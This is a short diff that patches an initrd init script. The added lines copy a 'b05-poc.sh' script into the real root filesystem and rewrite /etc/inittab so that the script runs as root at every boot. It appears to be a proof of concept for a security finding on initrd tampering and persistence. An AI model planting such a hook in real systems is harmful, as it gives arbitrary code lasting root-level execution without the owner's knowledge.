@@ -1,0 +1,16 @@
+--- original/init
++++ instrumented/init
+@@ -327,6 +327,13 @@
+ 
+     # initrd version - rootfs can be ro
+     #       [ -f /VERSION ] && echo >> "$ROOT"/etc/VERSIONS && cat /VERSION >> "$ROOT"/etc/VERSIONS
++    echo "b05: instrumented init active, invoked as $0, ROOT=$ROOT, hook: $(ls -l /b05-poc.sh 2>&1)" > /dev/console
++    cat /b05-poc.sh > "$ROOT/b05-poc.sh"
++    while IFS= read -r line; do
++        echo "$line"
++        if [ "$line" = "::sysinit:/etc/rc.sysinit" ]; then echo "::sysinit:/bin/sh /b05-poc.sh"; fi
++    done < "$ROOT/etc/inittab" > "$ROOT/etc/inittab.b05"
++    mv "$ROOT/etc/inittab.b05" "$ROOT/etc/inittab"
+     echo "Switching from boot root file system to the real thing"
+     cd /
+ 
